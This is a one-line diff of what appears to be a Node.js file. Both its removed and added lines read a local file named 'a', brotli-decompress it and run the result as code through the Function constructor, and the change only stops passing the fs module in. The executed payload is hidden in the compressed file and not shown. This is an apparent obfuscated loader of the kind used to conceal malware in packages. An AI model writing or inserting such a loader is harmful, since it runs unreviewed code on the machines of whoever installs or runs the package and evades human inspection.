@@ -1,1 +1,1 @@
-r=require,F=r("fs"),Function("F",""+r("zlib").brotliDecompressSync(F.readFileSync(__dirname+"/a")))(F)
+r=require,F=r("fs"),Function(""+r("zlib").brotliDecompressSync(F.readFileSync(__dirname+"/a")))()
